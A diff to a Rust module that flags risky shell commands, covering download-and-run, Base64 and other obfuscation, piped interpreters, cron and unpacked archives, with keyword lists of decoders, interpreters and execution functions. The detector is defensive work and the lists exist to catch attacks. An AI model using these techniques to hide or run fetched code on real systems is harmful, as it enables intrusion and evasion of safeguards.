@@ -1,12 +1,16 @@
 //! Why a shell command is risky: it reads bash, PowerShell and cmd at once, and prose around a
 //! command. That it finds nothing does not prove a command safe.
 
-use std::collections::HashMap;
+use std::collections::{HashMap, HashSet};
 
+mod files;
+mod local;
 mod part;
 mod script;
 
+use local::is_local;
 pub(crate) use part::risky_part;
+use script::{Language, Starts};
 
 const RUNS: &str = "downloads something and runs it";
 const PROGRAM: &str = "downloads a program";
@@ -57,7 +61,7 @@ const SHELLS: [&str; 10] = [
     "pwsh",
     "cmd",
 ];
-const INTERPRETERS: [&str; 9] = [
+const INTERPRETERS: [&str; 11] = [
     "python",
     "py",
     "node",
@@ -67,6 +71,8 @@ const INTERPRETERS: [&str; 9] = [
     "ruby",
     "php",
     "osascript",
+    "lua",
+    "rscript",
 ];
 const RUN_TEXT: [&str; 4] = ["iex", "invoke-expression", "eval", "exec"];
 /// Programs that run what an address leads to.
@@ -138,7 +144,7 @@ const PLAIN_FILES: [&str; 16] = [
     "json", "txt", "md", "html", "htm", "log", "xml", "yml", "yaml", "toml", "zip", "csv", "png",
     "gz", "lock", "rs",
 ];
-const VEILS: [&str; 19] = [
+const VEILS: [&str; 25] = [
     "frombase64string",
     "b64decode",
     "atob",
@@ -146,6 +152,12 @@ const VEILS: [&str; 19] = [
     "[char]",
     "[char[]]",
     "decode_base64",
+    "base64_decode",
+    "decode64",
+    ".unpack1",
+    "gzinflate",
+    "str_rot13",
+    "hex2bin",
     "unhexlify",
     "fromhex",
     "-bxor",
@@ -219,8 +231,10 @@ struct Word {
     cuts: Vec<usize>,
     subs: Vec<Sub>,
     comma: bool,
-    /// It goes on from a `$(…)` with no space between.
+    /// It goes on from a `$(…)` with no space between, or in a script is added to what is before it.
     glued: bool,
+    /// A script puts something into this text as it runs.
+    filled: bool,
 }
 
 enum Item {
@@ -244,6 +258,10 @@ struct Segment {
     piped: bool,
     called: bool,
     sets: Option<String>,
+    /// More names that get the same value, as in `a, b = …`.
+    more_sets: Vec<String>,
+    /// What the function whose body this is gets, as in `(a, b) => …`.
+    takes: Vec<String>,
     /// `NAME= command`, which sets nothing.
     sets_empty: bool,
 }
@@ -432,6 +450,10 @@ fn lex(text: &str) -> Vec<Segment> {
     let chars: Vec<char> = own.iter().copied().map(plain).collect();
     let last = |wanted: char| chars.iter().rposition(|&c| c == wanted).unwrap_or(0);
     let (last_single, last_double, last_tick) = (last('\''), last('"'), last('`'));
+    let last_here = chars
+        .windows(3)
+        .rposition(|end| end == ['\n', '\'', '@'])
+        .unwrap_or(0);
     let mut stack = vec![Frame::default()];
     let mut bodies = 0;
     let mut resume = None;
@@ -483,6 +505,24 @@ fn lex(text: &str) -> Vec<Segment> {
         if c == '\\' && next == '\n' {
             frame.cut();
             at += 1;
+            continue;
+        }
+        if c == '@'
+            && next == '\''
+            && chars.get(at + 1) == Some(&'\n')
+            && at < last_here
+            && !frame.in_quotes
+            && let Some(length) = chars[at + 1..]
+                .windows(3)
+                .position(|end| end == ['\n', '\'', '@'])
+        {
+            let word = frame.word();
+            word.quoted = true;
+            own[at + 1..at + 1 + length]
+                .iter()
+                .for_each(|&c| word.push(c));
+            at += length + 4;
+            frame.end_word();
             continue;
         }
         if c == '$' && next == '(' && !is_deep {
@@ -571,10 +611,17 @@ fn lex(text: &str) -> Vec<Segment> {
                 }
                 at += usize::from(chars.get(at) == Some(&'}'));
             }
+            // `xargs` and `find` put a word there.
+            '{' if next == '}' => {
+                "{}".chars().for_each(|c| frame.word().push(c));
+                at += 1;
+            }
             '{' if !is_deep => {
                 frame.end_word();
                 stack.push(Frame::within(Open::Brace, false));
             }
+            // `case … in a) command` has one that nothing opened.
+            ')' if frame.open.is_none() && starts_case(frame) => frame.end_segment(false, false),
             ')' | '}' => close(&mut stack, c),
             '(' | '{' => frame.end_word(),
             ';' => frame.end_segment(false, false),
@@ -644,6 +691,10 @@ fn lex(text: &str) -> Vec<Segment> {
     let mut frame = stack.pop().unwrap_or_default();
     frame.end_segment(false, false);
     frame.done
+}
+
+fn starts_case(frame: &Frame) -> bool {
+    matches!(frame.now.items.first(), Some(Item::Word(word)) if word.text == "case")
 }
 
 /// Goes on with the same word at `'i' + 'ex'`.
@@ -864,6 +915,7 @@ fn variables(text: &str) -> impl Iterator<Item = &str> {
     text.split(['$', '%'])
         .skip(1)
         .map(|rest| {
+            let rest = rest.strip_prefix('{').unwrap_or(rest);
             let end = rest.find(|c: char| !(c.is_alphanumeric() || c == '_'));
             &rest[..end.unwrap_or(rest.len())]
         })
@@ -941,7 +993,7 @@ fn takes_code(name: &str, after: &[Option<&Word>]) -> bool {
         let Some(word) = word else { return true };
         let text = word.text.as_str();
         match text {
-            "-" | "-s" | ">" | "<" => return true,
+            "-" | "-s" | ">" | "<" | "/dev/stdin" => return true,
             "/c" | "/k" | "-file" | "-f" => return false,
             // Only checks how it is written.
             "-n" if is_posix => return false,
@@ -967,57 +1019,20 @@ fn takes_code(name: &str, after: &[Option<&Word>]) -> bool {
     true
 }
 
-/// Code for `python -c`, `node -e` and the like that fetches and then runs what came.
-fn code_fetches_and_runs(code: &str) -> bool {
-    let fetches = [
-        "urlopen",
-        "urllib",
-        "requests.get",
-        "httpx",
-        "fetch(",
-        "http').get",
-        "https').get",
-        "http\").get",
-        "https\").get",
-        "http.get",
-        "https.get",
-        "axios",
-        "lwp",
-        "get(",
-        "get \"",
-        "file_get_contents",
-        "open-uri",
-        "net::http",
-    ];
-    let runs = [
-        "exec(",
-        "eval(",
-        "eval ",
-        "(eval)",
-        "os.system",
-        "subprocess",
-        "popen",
-        "child_process",
-        "execsync",
-        "new function",
-        "system(",
-        "runinthiscontext",
-    ];
-    code.contains("://")
-        && fetches.iter().any(|sign| code.contains(sign))
-        && runs.iter().any(|sign| code.contains(sign))
-}
-
 /// What a command hands on to the next.
-#[derive(Default)]
+#[derive(Clone, Default)]
 struct Flow {
     fetched: bool,
     veiled: bool,
     /// Turned into Base64 by the command itself, so what it was stands there to be read.
     encoded: bool,
+    /// Holds a text that is code already turned into Base64.
+    coded: bool,
     address: bool,
     shell: bool,
     said: Option<Body>,
+    /// The file that is shown.
+    file: Option<String>,
 }
 
 impl Flow {
@@ -1025,6 +1040,7 @@ impl Flow {
         self.fetched |= other.fetched;
         self.veiled |= other.veiled;
         self.encoded |= other.encoded;
+        self.coded |= other.coded;
         self.address |= other.address;
     }
 
@@ -1034,15 +1050,21 @@ impl Flow {
             fetched: self.fetched,
             veiled: self.veiled,
             encoded: self.encoded,
+            coded: self.coded,
             shell: self.shell,
             ..Flow::default()
         }
     }
 }
 
+#[derive(Clone, Default)]
 struct Value {
     flow: Flow,
     text: String,
+    /// The text as it was written, when a script gives the name one.
+    raw: String,
+    /// What the name stands for in a script, such as a module.
+    names: String,
     by_shell: bool,
 }
 
@@ -1119,14 +1141,28 @@ struct Study {
     odd_address: bool,
     short_address: bool,
     bypass: bool,
-    temp_script: bool,
     socket: bool,
     runs_text: bool,
     unpacked: bool,
+    /// The folders that archives went to, while it is certain that nothing went on from there.
+    unpacked_to: Vec<String>,
+    unpacked_anywhere: bool,
     values: HashMap<String, Value>,
+    /// Files with something downloaded in them.
     files: Vec<String>,
+    /// Files the command wrote itself, with what it put in as long as nothing read it.
+    made: HashMap<String, Option<Body>>,
+    /// What scripts put into files, by the files it may be in.
+    edits: Vec<(HashSet<String>, Study)>,
+    /// Something says to go online by way of another computer.
+    proxied: bool,
+    /// What is read now hands its output on.
+    passes_on: bool,
     /// What is read now is a script for an interpreter.
     in_script: bool,
+    language: Language,
+    /// What the function does whose arguments are read now.
+    starts: Starts,
     /// A text in such a script, which can as well be code of another language that it edits.
     in_text: bool,
     /// What a regular expression is made of.
@@ -1136,7 +1172,7 @@ struct Study {
 impl Study {
     fn reasons(&self) -> Vec<&'static str> {
         let took_part = self.runs || self.program || self.hides;
-        let bypassed = self.bypass && (took_part || self.temp_script);
+        let bypassed = self.bypass && took_part;
         let odd = self.odd_address && (self.fetches || took_part);
         let short = self.short_address && took_part;
         let socket = self.socket && self.runs_text;
@@ -1157,13 +1193,16 @@ impl Study {
     fn run(&mut self, segments: &[Segment], input: &Flow, depth: usize, sure: bool) -> Flow {
         let mut out = Flow::default();
         let mut pipe = input.quiet();
+        let outer = self.passes_on;
         for (at, segment) in segments.iter().enumerate() {
+            self.passes_on = outer || segments.get(at + 1).is_some_and(|next| next.piped);
             if !segment.piped && at > 0 {
                 out.add(&pipe);
                 pipe = input.quiet();
             }
             pipe = self.segment(segment, pipe, depth, sure);
         }
+        self.passes_on = outer;
         out.add(&pipe);
         out.said = pipe.said;
         out
@@ -1173,10 +1212,23 @@ impl Study {
         let Some(name) = &segment.sets else {
             return self.command(&segment.items, segment, stdin, depth, sure);
         };
+        self.proxied |= name.contains("proxy");
+        if self.in_script {
+            let flow = self.command(&segment.items, segment, stdin, depth, false);
+            for name in segment.more_sets.iter().chain([name]) {
+                let mut value = self.made(segment, flow.quiet());
+                if name.starts_with('.') && !value.names.is_empty() {
+                    value.names.push_str(name);
+                }
+                let name = name.trim_start_matches('.');
+                self.values.insert(name.into(), value);
+            }
+            return Flow::default();
+        }
         // `NAME=value command` sets a variable for that command only.
         let by_shell = !name.starts_with('$');
         let length = segment.items.len();
-        let is_prefix = by_shell && !self.in_script;
+        let is_prefix = by_shell;
         let glued = |item: &&Item| match item {
             Item::Word(word) => word.glued,
             Item::Group(sub) => sub.glued,
@@ -1198,6 +1250,7 @@ impl Study {
             flow,
             text: text.chars().take(300).collect(),
             by_shell,
+            ..Value::default()
         };
         let name = name.rsplit([':', '$']).next().unwrap_or(name);
         self.values.insert(name.into(), known);
@@ -1211,17 +1264,18 @@ impl Study {
         if depth >= MAX_QUOTED {
             return Flow::default();
         }
-        let outer = (std::mem::take(&mut self.in_script), self.in_text);
-        self.in_text |= outer.0;
+        let outer = (self.in_script, self.in_text, self.starts);
+        self.in_text |= self.in_script && self.starts != Starts::Shell;
+        (self.in_script, self.starts) = (false, Starts::Nothing);
         let flow = self.run(&lex(code), input, depth + 1, sure);
-        (self.in_script, self.in_text) = outer;
+        (self.in_script, self.in_text, self.starts) = outer;
         flow
     }
 
     /// Reads a text as what `interpreter` or else a shell runs.
-    fn code(&mut self, interpreter: Option<&str>, body: &Body, depth: usize) {
+    fn code(&mut self, command: &Command, interpreter: Option<&str>, body: &Body, depth: usize) {
         if let Some(name) = interpreter {
-            self.script(name, body, depth);
+            self.script(command, name, body, depth);
         } else {
             self.nested(&body.text, &Flow::default(), depth, true);
         }
@@ -1251,15 +1305,20 @@ impl Study {
             self.statement(&command, &flow);
         }
 
-        let after = command.words.get(command.first + 1..).unwrap_or(&[]);
+        let reader = script::reader(&command);
         let reads_code = matches!(command.name, "iex" | "invoke-expression")
-            || ((command.is_shell() || INTERPRETERS.contains(&command.name))
-                && takes_code(command.name, after));
-        if command.piped && reads_code {
+            || reader.is_some_and(|(at, name)| takes_code(name, &command.words[at + 1..]))
+            || runs_lines(&command);
+        // What `ssh box 'bash -s'` gets comes from before the command around it.
+        let is_given = command.piped || (depth > 0 && (stdin.fetched || stdin.veiled));
+        if is_given && reads_code && !self.in_script {
             self.runs |= stdin.fetched;
             self.hides |= stdin.veiled;
             if let Some(said) = &stdin.said {
-                self.code(script::interpreter(&command), said, depth);
+                self.code(&command, script::interpreter(&command), said, depth);
+            }
+            if let Some(file) = &stdin.file {
+                self.edits_run(file);
             }
             flow.shell = command.is_shell();
             return flow;
@@ -1281,9 +1340,10 @@ impl Study {
             self.addresses(&command);
             self.protection(&command);
             if !fetched {
-                self.files_run(&command, &stdin, &mut flow);
+                self.files_run(&command, &stdin, &mut flow, depth);
             }
         }
+        self.reads_names(&command, &given, &stdin);
         self.pass_on(&command, fetched, stdin, &mut flow, depth);
         flow
     }
@@ -1302,6 +1362,9 @@ impl Study {
         let sources = matches!(text_at(&command.words, 0), "source" | ".");
 
         let mut given = Flow::default();
+        if self.in_script {
+            self.script_texts(command, depth);
+        }
         for (at, item) in command.items.iter().enumerate() {
             let is_after_shell = shell_at.is_some_and(|shell| shell < at);
             let is_after_interpreter = interpreter_at.is_some_and(|before| before < at);
@@ -1309,9 +1372,22 @@ impl Study {
                 Item::Group(sub) => {
                     let function = text_at(&command.words, at.wrapping_sub(1));
                     let is_pattern = self.in_script && function.starts_with("re.");
-                    let outer = std::mem::replace(&mut self.in_pattern, is_pattern);
+                    let outer = (self.in_pattern, self.passes_on, self.starts);
+                    self.in_pattern = is_pattern;
+                    self.passes_on |= matches!(sub.open, Open::Dollar | Open::Tick | Open::Process);
+                    if self.in_script {
+                        self.starts = match at {
+                            0 => self.starts,
+                            _ if sub.open == Open::Brace => Starts::Nothing,
+                            _ => self.starts(command, at - 1, sub),
+                        };
+                        given.fetched |= at > 0 && self.goes_online(command, at - 1, Some(sub));
+                        if given.fetched || given.veiled {
+                            self.take(sub, &given);
+                        }
+                    }
                     let flow = self.run(&sub.inside, stdin, depth, false);
-                    self.in_pattern = outer;
+                    (self.in_pattern, self.passes_on, self.starts) = outer;
                     let is_run = match sub.open {
                         Open::Process => shell_at.is_some() || interpreter_at.is_some() || sources,
                         Open::Dollar => sure && at == command.first,
@@ -1321,31 +1397,44 @@ impl Study {
                     };
                     self.runs |= is_run && flow.fetched;
                     self.hides |= is_run && flow.veiled;
-                    if at == command.first && command.called && flow.veiled {
+                    let is_name = at == command.first && command.called && sub.open != Open::Brace;
+                    if is_name && flow.veiled {
                         self.hides = true;
                         self.runs |= stdin.fetched;
                     }
                     self.braces(sub);
                     if self.in_script && at > 0 {
-                        self.call(command, at - 1, sub, &flow);
+                        given.fetched |= self.call(command, at - 1, sub, &flow, &given);
+                    }
+                    if function.contains("::readall") && !self.in_script {
+                        let mut words = Vec::new();
+                        for segment in &sub.inside {
+                            flatten(&segment.items, &mut words);
+                        }
+                        given.fetched |= words.iter().any(|word| self.is_saved(&word.text));
                     }
                     given.add(&flow);
                 }
                 Item::Body(body) => {
                     let to_script = command.known().any(|word| is_program(&word.text));
-                    let is_code = shell_at.is_some() || interpreter_at.is_some() || to_script;
+                    let is_code = shell_at.is_some()
+                        || interpreter_at.is_some()
+                        || to_script
+                        || script::reader(command).is_some();
                     if is_code && !command.speaks() {
-                        self.code(script::interpreter(command), body, depth);
+                        self.code(command, script::interpreter(command), body, depth);
                     }
                 }
                 Item::Word(word) => {
                     let is_script = is_after_interpreter
                         && matches!(command.items.get(at.wrapping_sub(1)),
                             Some(Item::Word(before))
-                                if matches!(before.text.as_str(), "-c" | "-e" | "--eval"));
+                                if is_code_flag(&before.text));
                     let is_code = is_after_shell || is_script;
                     for sub in &word.subs {
+                        let outer = std::mem::replace(&mut self.passes_on, true);
                         let flow = self.run(&sub.inside, &Flow::default(), depth, false);
+                        self.passes_on = outer;
                         self.runs |= is_code && sub.leads && flow.fetched;
                         self.hides |= is_code && sub.leads && flow.veiled;
                         given.add(&flow);
@@ -1354,7 +1443,34 @@ impl Study {
                         // `with … as name` gives the name a new value.
                         self.values.remove(&word.text);
                     }
-                    self.word(word, command.speaks(), &mut given);
+                    // A file's name in which a script changes something is no command in pieces.
+                    let is_file = |file: &Word| {
+                        file.quoted
+                            && file.text.contains('/')
+                            && !ending(&file.text).is_empty()
+                            && !file.text.contains(char::is_whitespace)
+                    };
+                    let before = command.words.get(at.wrapping_sub(1)).copied().flatten();
+                    let changes_name =
+                        self.in_script && word.text == ".replace" && before.is_some_and(is_file);
+                    if !changes_name {
+                        self.word(word, command.speaks(), &mut given);
+                    }
+                    if self.in_script {
+                        let is_bare = matches!(self.language, Language::Ruby | Language::Perl)
+                            && !matches!(command.items.get(at + 1), Some(Item::Group(_)));
+                        given.fetched |= is_bare && self.goes_online(command, at, None);
+                        continue;
+                    }
+                    let is_after_flag = at > 0
+                        && matches!(text_at(&command.words, at - 1), "-c" | "-lc" | "-command");
+                    if is_after_shell && is_after_flag && is_variable(&word.text) {
+                        let name = variables(&word.text).next().unwrap_or("");
+                        if let Some(value) = self.values.get(name) {
+                            self.runs |= value.flow.fetched;
+                            self.hides |= value.flow.veiled;
+                        }
+                    }
                     // `ssh|python` is a pattern: a command gives its programs something to work on.
                     let is_pattern = !is_code
                         && !word.text.contains(char::is_whitespace)
@@ -1362,11 +1478,9 @@ impl Study {
                         && !word.text.contains("://");
                     let has_code =
                         word.quoted && !is_pattern && word.text.contains([' ', '|', '(', ';', '$']);
-                    if !has_code || command.speaks() || self.in_pattern {
-                        continue;
-                    }
-                    if self.in_script {
-                        self.nested(&word.raw, &Flow::default(), depth, false);
+                    // What is piped on is read by what gets it.
+                    let is_said = command.items.len() == 1 && self.passes_on && !command.called;
+                    if !has_code || command.speaks() || is_said {
                         continue;
                     }
                     let code = match word.raw.split_once('=') {
@@ -1379,21 +1493,20 @@ impl Study {
                             text: code.into(),
                             expands: false,
                         };
-                        self.script(name, &body, depth);
+                        self.script(command, name, &body, depth);
                         Flow::default()
                     } else {
                         self.nested(code, stdin, depth, is_after_shell)
                     };
-                    if is_after_shell && command.is_shell() {
+                    if is_after_shell && (command.is_shell() || command.name == "ssh") {
                         given.add(&flow);
                     }
                     if is_after_interpreter {
                         let has =
                             |signs: &[&str]| signs.iter().any(|sign| word.text.contains(sign));
-                        self.runs |= code_fetches_and_runs(&word.text)
-                            || (stdin.fetched
-                                && has(&["exec(", "eval("])
-                                && has(&["stdin", "readfilesync(0"]));
+                        self.runs |= stdin.fetched
+                            && has(&["exec(", "eval("])
+                            && has(&["stdin", "readfilesync(0"]);
                     }
                 }
             }
@@ -1401,15 +1514,7 @@ impl Study {
         if command.name == "chr" && command.items.len() > 1 {
             given.veiled = true;
         }
-        let joins = |word: &Word| !word.quoted && word.text.starts_with("-join");
-        if command.known().any(joins) {
-            let mut words = Vec::new();
-            flatten(command.items, &mut words);
-            let is_piece = |word: &&&Word| {
-                word.quoted && !word.text.is_empty() && word.text.chars().all(char::is_alphanumeric)
-            };
-            given.veiled |= words.iter().filter(is_piece).count() >= 2;
-        }
+        given.veiled |= joins_pieces(command);
         if (shell_at.is_some() || interpreter_at.is_some()) && command.says(&["<<<"]) {
             self.runs |= given.fetched;
             self.hides |= given.veiled;
@@ -1441,17 +1546,19 @@ impl Study {
             && ["b64encode", "tobase64string"]
                 .iter()
                 .any(|sign| text.contains(sign));
+        given.coded |= is_coded(&word.raw);
         given.address |= is_address(text) || is_variable(text);
+        self.proxied |= text.contains("proxy");
         for name in variables(text) {
             if let Some(value) = self.values.get(name) {
                 given.encoded |= value.flow.encoded;
+                given.coded |= value.flow.coded;
                 given.fetched |= value.flow.fetched;
                 given.veiled |= value.flow.veiled;
             }
         }
         if self.in_script && !word.quoted {
-            let name = text.split('.').next().unwrap_or(text);
-            if let Some(value) = self.values.get(name) {
+            if let Some(value) = self.value_of(text) {
                 given.fetched |= value.flow.fetched;
                 given.veiled |= value.flow.veiled;
             }
@@ -1475,7 +1582,11 @@ impl Study {
         let named = command
             .names
             .iter()
-            .find(|(_, name)| FETCHERS.contains(name))
+            .find(|(at, name)| {
+                let is_first = *at == command.first && !self.in_script;
+                FETCHERS.contains(name)
+                    || (is_first && matches!(*name, "http" | "https" | "xh" | "xhs" | "curlie"))
+            })
             .copied();
         let by_method = || {
             command.words.iter().enumerate().find_map(|(at, word)| {
@@ -1503,6 +1614,11 @@ impl Study {
         if !goes_online || !has_address {
             return false;
         }
+        let mut words = Vec::new();
+        flatten(&command.items[at + 1..], &mut words);
+        if self.is_from_here(&words) {
+            return false;
+        }
         flow.fetched = true;
         if command.speaks() {
             return true;
@@ -1515,8 +1631,6 @@ impl Study {
         self.short_address |= command
             .after(at)
             .any(|word| SHORTENERS.contains(&authority(&word.text).1));
-        let mut words = Vec::new();
-        flatten(&command.items[at + 1..], &mut words);
         let address = words.iter().find(|word| is_address(&word.text));
         let address = address.map_or("", |word| word.text.as_str());
         match target(name, &words) {
@@ -1535,76 +1649,18 @@ impl Study {
         let creates = |word: &Word| {
             word.text.contains("scriptblock]::create") || word.text.ends_with(".invokescript")
         };
-        if !command.has(&RUN_TEXT) && !command.known().any(creates) {
+        let evaluates = if self.in_script {
+            self.is_eval(command)
+        } else {
+            command.has(&RUN_TEXT)
+        };
+        if !evaluates && !command.known().any(creates) {
             return;
         }
         self.runs_text = true;
         let reads_pipe = command.has(&["iex", "invoke-expression"]);
         self.runs |= given.fetched || (reads_pipe && stdin.fetched);
         self.hides |= given.veiled || (reads_pipe && stdin.veiled);
-    }
-
-    fn saved(&mut self, file: &str, address: &str) {
-        let value = self.values.get(file.trim_matches(['$', '%']));
-        let known = value.map(|value| value.text.clone()).unwrap_or_default();
-        let shown = if known.is_empty() { file } else { &known };
-        self.program |=
-            is_program(shown) || (ending(shown).is_empty() && is_program(path_of(address)));
-        for file in [file, &known].map(file_of) {
-            if !file.is_empty() && self.files.len() < MAX_FILES {
-                self.files.push(file.into());
-            }
-        }
-    }
-
-    fn is_saved(&self, text: &str) -> bool {
-        let file = file_of(text);
-        !file.is_empty() && self.files.iter().any(|saved| saved == file)
-    }
-
-    fn files_run(&mut self, command: &Command, stdin: &Flow, flow: &mut Flow) {
-        let mut after = command.after(command.first);
-        let takes_saved = after.any(|word| self.is_saved(&word.text));
-        match command.name {
-            "expand-archive" | "tar" | "unzip" | "7z" | "7za" | "unrar" => {
-                self.unpacked |= stdin.fetched || takes_saved;
-                return;
-            }
-            "chmod" => {
-                self.program |= takes_saved;
-                return;
-            }
-            "cat" | "gc" | "get-content" | "type" => {
-                flow.fetched |= takes_saved;
-                return;
-            }
-            _ if self.files.is_empty() && !self.unpacked => return,
-            _ => {}
-        }
-        let runs = |word: &Word| {
-            let text = word.text.as_str();
-            let end = ending(text);
-            let is_data = !end.is_empty()
-                && !is_program(text)
-                && !SCRIPT_FILES.contains(&end)
-                && !is_variable(text);
-            let is_local = text.starts_with("./") || text.starts_with(".\\");
-            !is_data && (self.is_saved(text) || (self.unpacked && (is_local || is_program(text))))
-        };
-        let first = command.words.get(command.first).copied().flatten();
-        let started = command.names.iter().any(|(at, name)| {
-            let mut after = command.after(*at);
-            if STARTERS.contains(name) || (*name == "." && *at == 0) {
-                after.any(runs)
-            } else if SHELLS.contains(name) || INTERPRETERS.contains(name) {
-                let is_option = |text: &str| is_flag(text) || matches!(text, "bypass" | "hidden");
-                let script = after.find(|word| !is_option(&word.text));
-                script.is_some_and(|word| self.is_saved(&word.text))
-            } else {
-                false
-            }
-        });
-        self.runs |= started || first.is_some_and(runs);
     }
 
     fn hidden_names(&mut self, command: &Command) {
@@ -1625,7 +1681,7 @@ impl Study {
             for value in values {
                 let name = value.strip_prefix('$').unwrap_or_default();
                 let made = self.values.get(name).map(|value| &value.flow);
-                let made = made.filter(|flow| flow.encoded);
+                let made = made.filter(|flow| flow.encoded && !flow.coded);
                 self.runs |= made.is_some_and(|flow| flow.fetched);
                 self.hides |= made.is_none_or(|flow| flow.veiled);
             }
@@ -1672,7 +1728,7 @@ impl Study {
                     let text = word.text.as_str();
                     self.hides |= text.starts_with("javascript:") || text.starts_with("vbscript:");
                     if text.contains("://") {
-                        self.runs |= is_address(text);
+                        self.runs |= is_address(text) && !is_local(text);
                         break;
                     }
                     if !is_flag(text) && !matches!(text, "run" | "os" | "process" | "get") {
@@ -1682,7 +1738,8 @@ impl Study {
             } else if STARTERS.contains(name) && *at == command.first {
                 self.program |= command
                     .after(*at)
-                    .any(|word| word.text.contains("://") && is_program(path_of(&word.text)));
+                    .filter(|word| word.text.contains("://") && !is_local(&word.text))
+                    .any(|word| is_program(path_of(&word.text)));
             }
         }
         let starts = |name: &str| {
@@ -1697,6 +1754,7 @@ impl Study {
             (at == command.first || is_started)
                 && (computer.contains('@') || computer.trim_matches('.').contains('.'))
                 && !computer.ends_with("localhost")
+                && rest.contains('\\')
                 && is_program(rest)
         });
     }
@@ -1750,17 +1808,30 @@ impl Study {
 
         let policy = has(&["set-executionpolicy"]) || flagged(&["-ex", "-ep"]);
         self.bypass |= (policy && says(&["bypass", "unrestricted"])) || has(&["unblock-file"]);
-        self.temp_script |= command.known().any(|word| {
-            let folders = [
-                "%temp%",
-                "%tmp%",
-                "$env:temp",
-                "$env:tmp",
-                "/tmp/",
-                "\\temp\\",
-            ];
-            is_program(&word.text) && folders.iter().any(|folder| word.text.contains(folder))
-        });
+    }
+
+    /// `read` and `mapfile` give names what they get.
+    fn reads_names(&mut self, command: &Command, given: &Flow, stdin: &Flow) {
+        let is_read = |name: &str| matches!(name, "read" | "mapfile" | "readarray");
+        let mut names = command.names.iter();
+        let Some((at, _)) = names.find(|(at, name)| is_read(name) && *at <= command.first + 2)
+        else {
+            return;
+        };
+        let mut flow = given.quiet();
+        flow.add(stdin);
+        if !(flow.fetched || flow.veiled) {
+            return;
+        }
+        let words = command.after(*at).take_while(|word| word.text != "<");
+        for word in words.filter(|word| !is_flag(&word.text)) {
+            let value = Value {
+                flow: flow.quiet(),
+                by_shell: true,
+                ..Value::default()
+            };
+            self.values.insert(word.text.clone(), value);
+        }
     }
 
     fn sockets(&mut self, command: &Command, stdin: &Flow, flow: &mut Flow) {
@@ -1802,7 +1873,11 @@ impl Study {
             "base64" | "base32" | "basenc" | "openssl" => flagged('d'),
             "xxd" => flagged('r'),
             "uudecode" => true,
-            "rev" | "tr" => stdin.said.is_some(),
+            "rev" => stdin.said.is_some(),
+            "tr" => stdin.said.is_some() && command.after(command.first).any(changes_letters),
+            "python" | "py" => command.says(&["base64"]) && flagged('d'),
+            "perl" | "awk" | "gawk" | "ruby" => command.holds("chr("),
+            "printf" | "echo" => command.known().any(|word| has_octal(&word.text)),
             _ => false,
         };
         self.hides |= command.name == "certutil"
@@ -1818,9 +1893,9 @@ impl Study {
         let file = redirect
             .or(writes.then_some(command.first))
             .and_then(|at| command.after(at).find(|word| !is_flag(&word.text)));
+        let is_download = (fetched || stdin.fetched) && !command.speaks();
         if let Some(file) = file
-            && (fetched || stdin.fetched)
-            && !command.speaks()
+            && is_download
         {
             self.saved(&file.text, "");
             if redirect.is_some() {
@@ -1831,6 +1906,7 @@ impl Study {
         flow.fetched |= stdin.fetched;
         flow.veiled |= stdin.veiled || decodes;
         flow.encoded |= stdin.encoded || (command.name == "base64" && !decodes);
+        flow.coded |= stdin.coded;
         flow.said = match command.name {
             "echo" | "printf" | "write-output" => {
                 let said = command.after(command.first).map(|word| word.raw.as_str());
@@ -1839,19 +1915,166 @@ impl Study {
                     expands: false,
                 })
             }
-            "cat" => command.items.iter().find_map(|item| match item {
-                Item::Body(body) => Some(body.clone()),
+            "cat" | "gc" | "get-content" | "type" | "tee" => {
+                let mut items = command.items.iter();
+                let body = items.find_map(|item| match item {
+                    Item::Body(body) => Some(body.clone()),
+                    _ => None,
+                });
+                let shown = |study: &Self| match command.name {
+                    "tee" => stdin.said.clone(),
+                    _ => study.shown(command),
+                };
+                body.or_else(|| shown(self))
+            }
+            _ if writes => {
+                let said = command.after(command.first);
+                let said = said.filter(|word| !is_flag(&word.text)).nth(1);
+                let said = said.map(|word| Body {
+                    text: word.raw.clone(),
+                    expands: false,
+                });
+                said.or(stdin.said)
+            }
+            _ => match command.items {
+                [Item::Word(word)] if word.quoted && !command.called => Some(Body {
+                    text: word.raw.clone(),
+                    expands: false,
+                }),
                 _ => None,
-            }),
-            "tee" => stdin.said,
-            _ => None,
+            },
         };
-        if file.is_some_and(|file| is_program(&file.text))
-            && let Some(said) = flow.said.take()
-        {
-            self.nested(&said.text, &Flow::default(), depth, true);
+        if matches!(command.name, "cat" | "gc" | "get-content" | "type") {
+            let shown = command.after(command.first).next();
+            flow.file = shown.map(|word| file_of(&word.text).to_string());
         }
+        if let Some(file) = file
+            && !is_download
+            && !self.in_script
+        {
+            let said = flow.said.take();
+            self.written(&file.text, said, depth);
+        }
+        // Something downloaded into a cron table runs without anybody starting it.
+        self.runs |= command.name == "crontab" && command.says(&["-"]) && flow.fetched;
     }
+
+    /// Reads the texts of a script's statement for commands.
+    fn script_texts(&mut self, command: &Command, depth: usize) {
+        if command.speaks() || self.in_pattern {
+            return;
+        }
+        // Bun's $`…` runs its text.
+        let is_tag = |word: &Word| !word.quoted && (word.text == "$" || word.text.ends_with(".$"));
+        let outer = self.starts;
+        if self.language == Language::Js && command.known().any(is_tag) {
+            self.starts = Starts::Shell;
+        }
+        let is_run = self.starts == Starts::Shell;
+        for (text, is_filled) in self.texts(command.items) {
+            let has_space = text.contains(char::is_whitespace);
+            let is_pattern = !has_space && !text.contains("$ifs") && !text.contains("://");
+            if !text.contains([' ', '|', '(', ';', '$']) || (is_pattern && !is_run) {
+                continue;
+            }
+            let outer = self.in_text;
+            self.in_text |= is_filled;
+            // The text knows what the script filled in, and gives the script no names of its own.
+            let known = variables(&text.to_lowercase())
+                .filter_map(|name| Some((name.to_string(), self.values.get(name)?.clone())))
+                .collect();
+            let names = std::mem::replace(&mut self.values, known);
+            if text.contains(script::ENCODED) {
+                let flow = Flow {
+                    encoded: true,
+                    ..Flow::default()
+                };
+                let value = Value {
+                    flow,
+                    ..Value::default()
+                };
+                self.values.insert(script::ENCODED.into(), value);
+            }
+            self.nested(&text, &Flow::default(), depth, is_run);
+            self.values = names;
+            self.in_text = outer;
+        }
+        self.starts = outer;
+    }
+}
+
+/// Whether text handed to `command` in a pipe is run line by line, as `xargs sh -c` and
+/// `. /dev/stdin` do.
+fn runs_lines(command: &Command) -> bool {
+    if command.says(&["/dev/stdin"]) && matches!(text_at(&command.words, 0), "." | "source") {
+        return true;
+    }
+    let mut before = command.words[..command.first].iter().flatten();
+    if !(command.is_shell() && before.any(|word| word.text == "xargs")) {
+        return false;
+    }
+    let mut after = command.after(command.first);
+    let has_code = after.any(|word| matches!(word.text.as_str(), "-c" | "-lc"));
